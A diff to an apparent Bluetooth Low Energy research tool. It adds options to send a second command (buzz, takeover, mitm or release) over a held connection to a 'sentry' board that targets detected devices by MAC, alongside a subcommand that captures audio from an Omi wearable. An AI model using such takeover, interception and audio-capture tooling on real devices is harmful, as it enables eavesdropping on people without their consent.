@@ -260,6 +260,19 @@ async def cmd_sentry(args):
             await client.write_gatt_char(SENTRY_CMD, cmd, response=True)
             print("[victim] command written; watch the board log for occupy+buzz")
             await asyncio.sleep(5)
+            then = getattr(args, "then", None)
+            if then:
+                await asyncio.sleep(getattr(args, "then_after", 5.0))
+                if not client.is_connected:
+                    print("[victim] control connection DROPPED before --then (lost control)"); return
+                if then == "release":
+                    tcmd = bytes([0x04]); print("[victim] (same held connection) RELEASE during MITM")
+                else:
+                    top = {"buzz":0x01,"takeover":0x03,"mitm":0x05}.get(then,0x01)
+                    tcmd = bytes([top, typ]) + le; print(f"[victim] (same held connection) {then.upper()} during MITM")
+                await client.write_gatt_char(SENTRY_CMD, tcmd, response=True)
+                print("[victim] 2nd command written on the still-open control link")
+                await asyncio.sleep(3)
     except Exception as e:
         print(f"[victim] sentry error: {e}")
 
@@ -306,6 +319,10 @@ def main():
     s.add_argument("--secs", type=float, default=8.0, help="collect detections for N s before buzzing")
     s.add_argument("--target", default=None, help="target MAC (default: last in-scope detection)")
     s.add_argument("--action", default="buzz", choices=["buzz","takeover","mitm","release"])
+    s.add_argument("--then", default=None, choices=["buzz","takeover","mitm","release"],
+                   help="a 2nd command on the SAME held connection (proves control is kept mid-MITM)")
+    s.add_argument("--then-after", dest="then_after", type=float, default=5.0,
+                   help="seconds to hold before the --then command")
     s.set_defaults(fn=cmd_sentry)
     s = sub.add_parser("capture"); s.add_argument("--secs", type=float, default=15.0)
     s.add_argument("--audio-uuid", dest="audio_uuid", default=None, help="audio notify char UUID (default = Omi 19b10001)")
